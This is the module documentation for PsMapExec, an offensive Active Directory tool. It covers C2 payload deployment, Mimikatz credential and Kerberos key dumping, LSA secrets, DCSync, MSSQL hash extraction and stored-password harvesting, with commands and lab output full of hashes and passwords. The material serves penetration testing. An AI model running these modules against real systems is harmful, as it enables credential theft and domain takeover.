@@ -1,0 +1,1882 @@
+## Introduction
+
+In PsMapExec Modules are used to exececute premade scripts and blocks of code on remote systems. Likely, you have used similar premade code before NetExec where you might issue the following command to dump SAM hashes on a remote system;
+
+```
+nxc smb 10.10.10.100 -u user -p pass -d security.local --sam
+```
+Or in a similar fashion, like this with PsMapExec
+```
+PsMapExec smb -t 10.10.10.100 -u user -p pass -d security.local -m sam
+```
+Many of the modules in PsMapExec will produce a fair bit of output. By default module output is surpressed in the console and results are stored locally on disk and parsed within the console to only produce interesting information. If you wish to see the full output for each system you will need to append `-ShowOutput` to your commands.
+
+##
+***
+ 🔗 Table of Contents
+
+- [Amnesiac](#amnesiac)  
+- [Console History](#console-history)  
+- [ekeys](#ekeys)  
+- [Files](#files)  
+- [Filezilla](#filezilla)  
+- [Kerbdump](#kerbdump)  
+- [LogonPasswords](#logonpasswords)  
+- [LSA](#lsa)  
+- [MDF](#mdf)  
+- [Notepad](#notepad)  
+- [NTDS](#ntds)  
+- [NTLM](#ntlm)  
+- [SAM](#sam)  
+- [SCCM](#sccm)  
+- [SessionExec](#sessionexec)  
+- [SessionRelay](#sessionrelay)  
+- [SSH](#ssh)  
+- [TGTdeleg](#tgtdeleg)  
+- [VNC](#vnc)  
+- [Wi-FI](#wi-fi)  
+- [WinSCP](#winscp)
+- [LDAP / LDAPS](#ldap--ldaps)  
+
+
+
+## Amnesiac
+
+### Description
+
+This module automatically starts Amnesiac C2 in a seperate process on the attacking system. PsMapExec will then execute the appropriate payload on specified remote systems in order to establish a persistent connection back to the Amnesiac console window.
+
+Once a session has been established on the required remote systems, it is highly recommended to consult the Amnesiac documentation to aid in post-exploitation.
+
+Github: [https://github.com/Leo4j/Amnesiac](https://github.com/Leo4j/Amnesiac)
+
+Documentation: [https://leo4j.gitbook.io/amnesiac/get-started/quick-start](https://leo4j.gitbook.io/amnesiac/get-started/quick-start)
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value       | Description                              |
+|--------------|-------------|------------------------------------------|
+| -Scramble    | N/A         | Scrambles the pipe name to a alternate value |
+| -SuccessOnly | N/A         | Display only successful results          |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module Amnesiac
+```
+
+&nbsp;
+
+&nbsp;
+
+## ConsoleHistory
+
+### Description
+
+Enumerates for and reads the ConsoleHost\_history.txt file within each accessible user directory. This file can often contain credentialed information that has been stored within the terminal.
+
+For each system output is stored in `$pwd\PME\PME\Console History\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter    | Value | Description                              |
+|--------------|-------|------------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results          |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module ConsoleHistory -ShowOutput
+```
+### Example Output
+```
+PS > PsMapExec wmi -Targets all -Module ConsoleHistory -ShowOutput
+
+WMI   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [*] NO RESULTS
+WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SUCCESS
+
+-----[Administrator]-----
+add-computer -DomainName security.local -DomainCredential security.local\administrator
+ipconfig
+
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+]SUCCESS
+
+-----[Administrator.SECURITY]-----
+whoami ; hostname
+get-service | Select-Object -First 15 |FL
+sqlcmd -S sqlserver01.contoso.local\SQLEXPRESS -U sqluser -P P@ssw0rd123
+
+-----[arbiter]-----
+ssh arbiter@10.10.10.100
+```
+
+&nbsp;
+
+&nbsp;
+
+## eKeys
+
+Executes Mimikatz's `sekurlsa::ekeys` on each target system to retrieve Kerberos encryption keys.
+
+For each system output is stored in `$pwd\PME\eKeys\`
+
+## Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter    | Value | Description |
+|-------------|-------|-------------|
+| -NoParse    | N/A   | If specified, PsMapExec will not automatically parse output from all target systems and identify accounts that belong to privileged groups. |
+| -ShowOutput | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A  | Display only successful results |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module eKeys -ShowOutput
+```
+### Example Output (Parsing)
+```
+PS > PsMapExec wmi -Targets all -Module ekeys -ShowOutput
+
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard    [+] SUCCESS
+
+OtkMCEyH(powershell) # token::elevate
+TOkEn ID  : 0
+usER namE : 
+SID NaME  : NT AUTHORITY\SYSTEM
+
+584	{0;000003e7} 1 D 21623     	NT AUTHORITY\SYSTEM	S-1-5-18	(04g,21p)	Primary
+ --> Success!
+ - PRocesS tOKEN : {0;02186d64} 0 D 35156221  	SECURITY\Moe	S-1-5-21-1201573619-2117991115-2379797238-1115	(11g,24p)	Pri
+mary
+ - THreaD tOKEN  : {0;000003e7} 1 D 35205141  	NT AUTHORITY\SYSTEM	S-1-5-18	(04g,21p)	Impersonation (Delegation)
+
+OtkMCEyH(powershell) # sekurlsa::ekeys
+
+aUtHEnTICatION id : 0 ; 9945342 (00000000:0097c0fe)
+SESSion           : Interactive from 1
+User Name         : Administrator
+dOmAin            : SECURITY
+lOgOn seRVer      : DC01
+loGOn TIMe        : 18/05/2025 16:17:04
+siD               : S-1-5-21-1201573619-2117991115-2379797238-500
+
+	 - usERNAmE : Administrator
+	 - DoMAiN   : SECURITY.LOCAL
+	 - PASswOrd : (null)
+	 - keY list :
+	   aes256_hmaC       8bf4e9d571a39107152b782b0ea873cf7e874e09883592e9e91614f91bb0ce08
+	   rc4_hMAc_NT       602f5c34346bc946f9ac2c0922cd9ef6
+	   RC4_HmAC_OlD      602f5c34346bc946f9ac2c0922cd9ef6
+
+<-- Snip -->
+```
+
+
+### Parsing
+
+PsMapExec will parse the results from each system and present the results in a digestable and readable format. The notes field will highlight in yellow any interesting information about each result.
+
+The table below shows the possible values for the notes field.
+
+| Value                                      | Description |
+|--------------------------------------------|-------------|
+| AdminCount=1                               | The parsed account has an AdminCount value of 1. This means the account may hold some sort of privileged access within the domain. |
+| rc4_hmac_nt=Empty Password                 | The rc4 value is equal to that of an empty password. |
+| Cleartext Password                         | Cleartext password was parsed from the results. This is only highlighted on user accounts and omitted for computer accounts. |
+| Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of a high value group. |
+
+### Example Output (Parsing)
+```
+PS> PsMapExec wmi -Targets all -Module ekeys
+
+WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SUCCESS
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+
+Parsing Results
+
+-[MSSQL02.security.local]-
+
+Username    : security.local\Administrator
+aes256_hmac : 8bf4e9d571a39107152b782b0ea873cf7e874e09883592e9e91614f91bb0ce08
+rc4_hmac_nt : 602f5c34346bc946f9ac2c0922cd9ef6
+Notes       : [AdminCount=1] [Domain Admin] [Enterprise Admin] [Schema Admin] [Group Policy Creator Owner] 
+
+Username    : security.local\arbiter
+aes256_hmac : 843392598e6333d0cc5bf77cf7a5f15d64e669823ab6d747ed32d013f0915342
+rc4_hmac_nt : 58a478135a93ac3bf058a5ea0e8fdb71
+
+Username    : security.local\mssql02$
+aes256_hmac : 8ff6e135e27212cc3fa79927f28ec26ad81a098c42c55f83a84efb1ffa54ddde
+rc4_hmac_nt : b58cff1e40f33c061af24cd485a07f33
+
+
+-[Security-CA.security.local]-
+
+Username    : security.local\security-ca$
+aes256_hmac : 2e37844392f8fa1991f79e4d6f0220c017513787fe87865e352691e2d3b466bf
+rc4_hmac_nt : 6e0028f4965e20e922fde677e40f9831
+```
+
+&nbsp;
+
+&nbsp;
+
+## Files
+
+### Description
+
+The Files module will enumerate non-default files within the home and primary directories for each accessible user on the remote system.
+
+This can be used to help identify interesting files on each system for which may contain sensitive or credentialed information.
+
+For each system output is stored in `$pwd\PME\PME\User Files\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter    | Value | Description |
+|-------------|-------|-------------|
+| -ShowOutput | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A  | Display only successful results |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module Files -ShowOutput
+```
+
+### Example Output
+```
+PS C:\Users\moe> PsMapExec wmi -Targets all -username moe -Password Password123! -module files -ShowOutput
+
+WMI   10.10.10.17     MSSQL01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+----------------------------------------------------------------------------------------------
+[User] Administrator
+
+[Downloads]
+- firefox.msi (223080.02 KB)
+
+[Documents]
+- Sever_Backup_Passwords.xlsx (16.32 KB)
+
+[Desktop]
+- Add_Admin.ps1 (1.20 KB)
+- keepass_pw.7z (1.27 KB)
+- Passwords.txt (5.16 KB)
+----------------------------------------------------------------------------------------------
+
+----------------------------------------------------------------------------------------------
+[User] vagrant
+
+[Home]
+- .vbox_version (0.01 KB)
+----------------------------------------------------------------------------------------------
+```
+
+&nbsp;
+
+&nbsp;
+
+## FileZilla
+
+### Description
+
+This module iterates through each users `%APPDATA%` folder on the target host and identifies files associated with FileZilla that often store credentials such as:
+
+* `%AppData%\FileZilla\sitemanager.xml`
+* `%AppData%\FileZilla\recentservers.xml`
+
+Any discovered credentials will be decoded to the plaintext value if not encrypted by a master password.
+
+For each system output is stored in `$pwd\PME\PME\FileZilla\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module FileZilla -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets all -Module filezilla -ShowOutput
+
+WinRM   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+​
+Path: C:\Users\Administrator.SECURITY\AppData\Roaming\FileZilla\sitemanager.xml
+​
+=================================
+Host     : security.local
+Port     : 21
+User     : ftp
+Password : Password123!
+=================================
+
+=================================
+Host     : 10.10.100.29
+Port     : 221
+User     : grunt
+Password : HighCharity!!
+=================================
+
+WinRM   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [*] NO RESULTS
+```
+
+&nbsp;
+
+&nbsp;
+
+
+## KerbDump
+
+Dumps Kerberos tickets on the remote system. The code is based on PowerShell Kerberos by Michael Zhmaylo (MzHmO): [https://github.com/MzHmO/PowershellKerberos](https://github.com/MzHmO/PowershellKerberos)
+
+For each system output is stored in $pwd\PME\Tickets\KerbDump\\
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value              | Description |
+|--------------|--------------------|-------------|
+| -NoParse     | N/A                | If specified, PsMapExec will not automatically parse output from all target systems and identify accounts that belong to privileged groups. |
+| -ShowOutput  | N/A                | Displays each target's output to the console |
+| -SuccessOnly | N/A                | Display only successful results |
+| -Option      | kerbdump:monitor:5 | Runs on a loop on the remote host for 5 minutes collecting tickets |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module KerbDump -ShowOutput
+
+# Monitor collection for 15 minutes on remote host
+PsMapExec [Method] -targets All -Module KerbDump -ShowOutput -Option "kerbdump:monitor:15"
+```
+
+### Example Output
+```
+PS > PsMapExec smb -Targets all -Module kerbdump -ShowOutput
+
+SMB   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SUCCESS
+
+Service Name     : krbtgt/SECURITY.LOCAL
+EncryptionType   : AES256_CTS_HMAC_SHA1_96
+Ticket Exp       : 21/05/2025 04:00:42
+Server Name      : SECURITY.LOCAL@SECURITY.LOCAL
+UserName         : srv2012$@SECURITY.LOCAL
+Flags            : name_canonicalize, pre_authent, renewable, forwarded, forwardable
+Session Key Type : AES256_CTS_HMAC_SHA1_96n
+
+-[Ticket]-
+
+ doIFnjCCBZqgAwIBBaEDAgEWooIEnTCCBJlhggSVMIIEkaADAgEFoRAbDlNFQ1VSSVRZLkxPQ0FMoiMwIaADAgECoRowGBsGa3JidGd0Gw5TRUNVUklUWS5
+MT0NBTKOCBFEwggRNoAMCARKhAwIBAqKCBD8EggQ7NwR5BrieKrzx4jlVKlIW7mLyg16e0iMlTTfDLgeSthdc7wqOpufiEdS/0se5rJ2hVQynkk+UWArVBOO
+<-- Snip -->
+
+Service Name     : krbtgt/DEV.SECURITY.LOCAL
+EncryptionType   : AES256_CTS_HMAC_SHA1_96
+Ticket Exp       : 19/05/2025 02:03:24
+Server Name      : DEV.SECURITY.LOCAL@SECURITY.LOCAL
+UserName         : srv2012$@SECURITY.LOCAL
+Flags            : name_canonicalize, ok_as_delegate, pre_authent, renewable, forwardable
+Session Key Type : AES256_CTS_HMAC_SHA1_96n
+
+-[Ticket]-
+
+ doIFoTCCBZ2gAwIBBaEDAgEWooIEnDCCBJhhggSUMIIEkKADAgEFoRAbDlNFQ1VSSVRZLkxPQ0FMoicwJaADAgECoR4wHBsGa3JidGd0GxJERVYuU0VDVVJ
+JVFkuTE9DQUyjggRMMIIESKADAgESooIEPwSCBDvkJOOS6fspu8E6vL+ldWHJLHyp1TaqBatWOzVB1GMIo+kbU3xvQZmSYOOStjakNSwn2KYh0z9YEzMWZZF
+<-- Snip -->
+
+Service Name     : cifs/DC02.security.local
+EncryptionType   : AES256_CTS_HMAC_SHA1_96
+Ticket Exp       : 21/05/2025 04:00:42
+Server Name      : DC02.security.local@SECURITY.LOCAL
+UserName         : srv2012$@SECURITY.LOCAL
+Flags            : name_canonicalize, ok_as_delegate, pre_authent, renewable, forwardable
+Session Key Type : AES256_CTS_HMAC_SHA1_96n
+
+-[Ticket]-
+
+ doIGBjCCBgKgAwIBBaEDAgEWooIFAjCCBP5hggT6MIIE9qADAgEFoRAbDlNFQ1VSSVRZLkxPQ0FMoiYwJKADAgECoR0wGxsEY2lmcxsTREMwMi5zZWN1cml
+0eS5sb2NhbKOCBLMwggSvoAMCARKhAwIBAaKCBKEEggSdJ1UjM7kOwLFOptlABDiodhOqNSe5WbU+UYzfExGAnLoT19zGHPbP355okiC+ioWmMxKlasgkCh+
+<-- Snip -->
+```
+
+
+### Parsing
+
+PsMapExec will parse the results from each system and present the results in a digestable and readable format. The notes field will highlight in yellow any interesting information about each result.
+
+Tickets identified as a TGT will also show an easy command to execute directly after with PsMapExec to impersonate that account within the Impersonate field.
+
+The table below shows the possible values for the notes field.
+
+| Value                                      | Description |
+|--------------------------------------------|-------------|
+| TGT                                        | Represents a TGT ticket |
+| AdminCount=1                               | Identifies an account that may hold privileged permissions within the domain |
+| Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of one of these privileged groups |
+
+### Example Output (Parsing)
+```
+Parsing Results
+
+-[DC01.security.local-Tickets]-
+
+User Name     : security\Moe
+Service Name  : krbtgt/security.local
+Ticket Expiry : 20/05/2025 21:35:11
+Notes         : [Domain Admin] [TGT] 
+Impersonate   : PsMapExec -Targets all -Method smb -Ticket $xUAVFqZciwjQznsN
+
+User Name     : security\Administrator
+Service Name  : krbtgt/security.local
+Ticket Expiry : 18/05/2025 21:23:44
+Notes         : [Domain Admin] [Enterprise Admin] [Schema Admin] [Group Policy Creator Owner] [TGT] 
+Impersonate   : PsMapExec -Targets all -Method smb -Ticket $kpHbuTtVClYqLXdF
+
+-[MSSQL02.security.local-Tickets]-
+
+User Name     : security\Administrator
+Service Name  : krbtgt/security.local
+Ticket Expiry : 21/05/2025 05:43:03
+Notes         : [Domain Admin] [Enterprise Admin] [Schema Admin] [Group Policy Creator Owner] [TGT] 
+Impersonate   : PsMapExec -Targets all -Method smb -Ticket $eBsmwhNinRVqatpO
+
+User Name     : security\arbiter
+Service Name  : krbtgt/security.local
+Ticket Expiry : 19/05/2025 02:21:26
+Notes         : [TGT] 
+Impersonate   : PsMapExec -Targets all -Method smb -Ticket $JHhdIEATgZrNeBqF
+
+[*] Only interesting results have  been shown. Computer accounts are omitted
+[*] Run with -NoParse to prevent parsing results in the future
+[*] Each ticket has been stored in C:\Users\moe\PME\Tickets
+```
+
+
+&nbsp;
+
+&nbsp;
+
+## LogonPasswords
+
+Executes Mimikatz's `sekurlsa::logonpasswords` on the target system.
+
+Output for each system is stored in `$pwd\PME\LogonPasswords\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description |
+|--------------|-------|-------------|
+| -NoParse     | N/A   | If specified, PsMapExec will not automatically parse output from all target systems and identify accounts that belong to privileged groups. |
+| -Rainbow     | N/A   | When provided, collected hashes will be compared against an online database [ntlm.pw](https://ntlm.pw) |
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module LogonPasswords -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets servers -Module logonpasswords -ShowOutput
+
+WinRM   10.10.10.17     MSSQL01.security.local       Windows Server 2022 Standard      [+] SUCCESS
+
+<-- Snip -->
+
+OtkMCEyH(powershell) # sekurlsa::logonpasswords
+
+aUtHEnTICatION id : 0 ; 9945342 (00000000:0097c0fe)
+SESSion           : Interactive from 1
+User Name         : Administrator
+dOmAin            : SECURITY
+lOgOn seRVer      : DC01
+loGOn TIMe        : 18/05/2025 16:17:04
+siD               : S-1-5-21-1201573619-2117991115-2379797238-500
+	MSv :	
+	 [00000003] Primary
+	 - usERNAmE : Administrator
+	 - DoMAiN   : SECURITY
+	 - Ntlm     : 602f5c34346bc946f9ac2c0922cd9ef6
+	 - sHA1     : 1b4c7a2c1b58e59d184291da8436b4c9f3b26c50
+	 - Dpapi    : 67001f544cbcb8c06d0ad55a9f44ec79
+	tspKg :	
+	wdIgESt :	
+	 - usERNAmE : Administrator
+	 - DoMAiN   : SECURITY
+	 - PASswOrd : (null)
+	KERBerOS :	
+	 - usERNAmE : Administrator
+	 - DoMAiN   : SECURITY.LOCAL
+	 - PASswOrd : (null)
+	sSp :	
+	CredmAn :	
+
+<-- Snip -->
+```
+
+### Parsing
+
+PsMapExec will parse the results from each system and present the results in a digestable and readable format. The notes field will highlight in yellow any interesting information about each result. &#x20;
+
+The table below shows the possible values for the notes field.
+
+| Value                                      | Description |
+|--------------------------------------------|-------------|
+| AdminCount=1                               | The parsed account has an AdminCount value of 1. This means the account may hold some sort of privileged access within the domain. |
+| NTLM=Empty Password                       | The NTLM value is equal to that of an empty password. |
+| Cleartext Password                         | Cleartext password was parsed from the results. This is only highlighted on user accounts and omitted for computer accounts. |
+| Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of a high value group. |
+
+At the end of parsing all unique NTLM hashes will be shown in the console window. A Hashcat ready file will also be populated for collected NTLM hashes in `$pwd\PME\LogonPasswords\.AllUniqueNTLM.txt`
+
+### Example Output (Parsing)
+```
+Parsing Results
+
+
+-[DC01.security.local]-
+
+Username  : security\dc01$
+NTLM      : 04b219f63c94d1405ce3d11b64dcafe3
+
+Username  : security\administrator
+NTLM      : 602f5c34346bc946f9ac2c0922cd9ef6
+Notes     : [AdminCount=1] [Domain Admin]  [Enterprise Admin]  [Schema Admin]  [Group Policy Creator Owner] 
+
+-[MSSQL02.security.local]-
+
+Username  : security\arbiter
+NTLM      : 58a478135a93ac3bf058a5ea0e8fdb71
+
+Username  : security\administrator
+NTLM      : 602f5c34346bc946f9ac2c0922cd9ef6
+Notes     : [AdminCount=1] [Domain Admin]  [Enterprise Admin]  [Schema Admin]  [Group Policy Creator Owner] 
+
+Username  : security\mssql02$
+NTLM      : b58cff1e40f33c061af24cd485a07f33
+Password  : __:J^>H-xSm#Vz1*Bo )h.UAW6/g"imk+w?]e `)(d6v,s\A`,<>serEzD$b./<w&9P,2ZP3ayU'U(T&k@2Oq8/SXQbtOUA?gBOO\!+)uqvW
+TMz5Up7wJq\o
+
+-[SRV2012.security.local]-
+
+Username  : security\srv2012$
+NTLM      : d167e284b82d44414b3eb49cab3c98db
+Password  : -0P,Nv[ =1)%0&y,q!nfe-5>8,;k1an%w'*<k8\3oahnOo:Ix=h_lQH5W]&Lx*1UBx7)DC.peI77)MYqY*>1q&sj%6SAq?v-%rJwZ^sJwYeQ
+#6`jffD)$9Y2
+
+
+-------------------------------------- All collected NTLM User Hashes (Unique) --------------------------------------
+
+SECURITY\Administrator:602f5c34346bc946f9ac2c0922cd9ef6
+SECURITY\arbiter:58a478135a93ac3bf058a5ea0e8fdb71
+
+---------------------------------------------------------------------------------------------------------------------
+```
+
+&nbsp;
+
+&nbsp;
+
+## LSA
+
+Executes Mimikatz's `lsadump::secrets` on the target system.
+
+Output for each system is stored in `$pwd\PME\LSA\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module LSA -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec wmi -Targets all -Module lsa -ShowOutput
+
+WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SUCCESS
+OtkMCEyH(powershell) # token::elevate
+TOkEn ID  : 0
+usER namE : 
+SID NaME  : NT AUTHORITY\SYSTEM
+
+<-- Snip -->
+
+Local name : SECURITY-CA ( S-1-5-21-3711964894-3574166338-3279816048 )
+Domain name : SECURITY ( S-1-5-21-1201573619-2117991115-2379797238 )
+doMAin fQDN : security.local
+
+SubSystEm PoLicY : 1.18
+Key (LSA) : 1, default {5ccec7da-ce6c-f1a1-1603-bd620f5adf8e}
+  [00] {5ccec7da-ce6c-f1a1-1603-bd620f5adf8e} 089155f9725437690724e850c8a7a766b9e4b47f08b1d683d7d7875149fc3ed6
+
+seCReT  : $MACHINE.ACC
+cur/text: Ys4QWFKbb`D3U%,8xzZzB4B<Ld*EUMR2\vr-=PjrqVMq<L4)t+,9S3`+3(7kN`F:>RKK]MNj(L?*zpuw=Ik;VTOF>rT5pWm*q6@hb=T!i2rm(i
+Y^Axteh`2C
+    NtLm:6e0028f4965e20e922fde677e40f9831
+    SHA1:c54987aa5b2a5b61b2cb8395ee1b17d391028fe0
+old/text: Ys4QWFKbb`D3U%,8xzZzB4B<Ld*EUMR2\vr-=PjrqVMq<L4)t+,9S3`+3(7kN`F:>RKK]MNj(L?*zpuw=Ik;VTOF>rT5pWm*q6@hb=T!i2rm(i
+Y^Axteh`2C
+    NtLm:6e0028f4965e20e922fde677e40f9831
+    SHA1:c54987aa5b2a5b61b2cb8395ee1b17d391028fe0
+
+seCReT  : DPAPI_SYSTEM
+cur/Hex : 01 00 00 00 52 a2 71 88 6b f2 a2 67 64 64 3c 02 aa 93 9a 9f d8 2d e2 a0 76 3f d1 33 9e 98 7d f7 2c a8 b0 09 d0
+ d1 77 e6 09 5f 75 d2 
+    full: 52a271886bf2a26764643c02aa939a9fd82de2a0763fd1339e987df72ca8b009d0d177e6095f75d2
+    m/u : 52a271886bf2a26764643c02aa939a9fd82de2a0 / 763fd1339e987df72ca8b009d0d177e6095f75d2
+old/Hex : 01 00 00 00 38 7f 34 6e fb 32 df d3 ba 41 46 89 89 ce 36 16 08 65 20 cc 63 5e 11 dd 43 93 10 ab 45 0b 4a 60 6d
+ 52 1d 9b 26 06 67 cd 
+    full: 387f346efb32dfd3ba41468989ce3616086520cc635e11dd439310ab450b4a606d521d9b260667cd
+    m/u : 387f346efb32dfd3ba41468989ce3616086520cc / 635e11dd439310ab450b4a606d521d9b260667cd
+
+seCReT  : NL$KM
+cur/Hex : eb dc cc 16 6c 51 90 4d 94 74 3b 1e 89 df e1 ad 88 20 f9 c5 83 34 d4 bb 93 98 41 b2 6e d2 83 2b 68 5b b7 e3 b8
+ 0d d6 00 d4 75 6d 71 0a 87 a0 d0 83 80 f6 13 1a 26 a9 20 d9 f2 e6 26 7a 82 46 ff 
+old/Hex : eb dc cc 16 6c 51 90 4d 94 74 3b 1e 89 df e1 ad 88 20 f9 c5 83 34 d4 bb 93 98 41 b2 6e d2 83 2b 68 5b b7 e3 b8
+ 0d d6 00 d4 75 6d 71 0a 87 a0 d0 83 80 f6 13 1a 26 a9 20 d9 f2 e6 26 7a 82 46 ff
+```
+
+&nbsp;
+
+&nbsp;
+
+## MDF
+
+This module creates a Volume Shadow Copy of the running MSSQL database, allowing the master.mdf file to be safely copied even while in use. It then extracts the login password hashes found within the master database ready to be cracked with hashcat.
+
+Based on [Invoke-MDF](https://github.com/The-Viper-One/Invoke-DumpMDF)  
+Which is based on the original work of [XPN](https://github.com/xpn/Powershell-PostExploitation/blob/master/Invoke-MDFHashes/Get-MDFHashes.ps1)
+
+### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+| Parameter    | Value   | Description |
+|-------------|---------|-------------|
+| -ShowOutput | N/A     | Displays each target's output to the console |
+| -SuccessOnly | N/A    | Display only successful results |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module MDF -ShowOutput
+```
+```
+PsMapExec WinRM -Targets servers -Module mdf -ShowOutput
+
+WinRM   172.16.109.187  sql03.final.com    Windows Server 2019 Standard   [+] SUCCESS
+[+] Database successfully copied to: C:\Users\tina\AppData\Local\632364668.mdf
+
+Name  : sa
+Value : 0x020050B40C7843AC5C196F9375549D3566583A5C5D2E888353D0C3F9C973446A0
+
+WinRM   172.16.109.188  sql11.final.com    Windows Server 2019 Standard   [+] SUCCESS
+[+] Database successfully copied to: C:\Users\tina\AppData\Local\1390080740.mdf
+
+Name  : sa
+Value : 0x02003D821CF3B3D1DE294A3CFED043AD755B33D3258A39A706B3AA282F72A81D50
+```
+
+&nbsp;
+
+&nbsp;
+
+## Notepad
+
+This module searches for stored data in various applications in the following locations as referenced in the table below;
+
+| Application               | Location |
+|---------------------------|----------|
+| Notepad++                 | `C:\Users\<UserProfile>\AppData\Roaming\Notepad++\backup\` |
+| Notepad (Windows 11/Server 2025) | `C:\Users\<UserProfile>\AppData\Local\Packages\Microsoft.WindowsNotepad_*\LocalState\TabState\` |
+| Visual Studio Code        | `C:\Users\<UserProfile>\AppData\Roaming\Code\Backups` |
+| PowerShell_ISE           | `C:\Users\<UserProfile>\AppData\Local\Microsoft_Corporation\powershell_ise*\` |
+
+
+Default behavior in Windows 11 and Windows Server 2025 is to store Notepad files on disk in binary files. This module will attempt to extract readable strings from these files.
+
+For each system output is stored in `$pwd\PME\PME\Notepad\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module Notepad -ShowOutput
+```
+
+### Example Output
+```
+
+PS > PsMapExec wmi -Targets all -Module notepad -ShowOutput
+
+WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [*] NO RESULTS
+WMI   10.10.10.4      WS-Applocker.security.local   Windows 11 Pro                    [+] SUCCESS
+=========================================================================================
+File Path: C:\Users\moe\AppData\Local\Packages\Microsoft.WindowsNotepad_8wekyb3d8bbwe\LocalState\TabState\2d94e1de-9248-
+48e6-8ef4-63f9ec35c778.bin
+
+Must change the domain admin password to something longer than 5 characters..
+=========================================================================================
+
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+=========================================================================================
+File Path: C:\Users\Administrator.SECURITY\AppData\Roaming\Notepad++\backup\new 1@2025-05-21_202358
+
+SSH password for finance server:  P~@Sw0rd!)!
+=========================================================================================
+File Path: C:\Users\Administrator.SECURITY\AppData\Roaming\Notepad++\backup\new 2@2025-05-21_202414
+
+user1@security.local
+user2@security.local
+user3@security.local
+user4@security.local
+=========================================================================================
+
+WMI   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [*] NO RESULTS
+WMI   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [*] NO RESULTS
+```
+
+&nbsp;
+
+&nbsp;
+
+## NTDS
+
+Executes Mimikatz's `lsadump::dcsync` on the target system. Parses the NTDS file to replicate Secretsdump output. No files are created on disk on the target system.
+
+Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump`
+
+**Note:** There should be a link here to DCSync method as the outcome is the same.
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description |
+|--------------|-------|-------------|
+| -NoParse     | N/A   | Will omit parsing output from the method. Will simply extract the NTDS file in a hashcat-friendly format |
+| -Rainbow     | N/A   | When provided, collected hashes will be compared against an online database ([ntlm.pw](https://ntlm.pw)) |
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results |
+
+### Usage
+
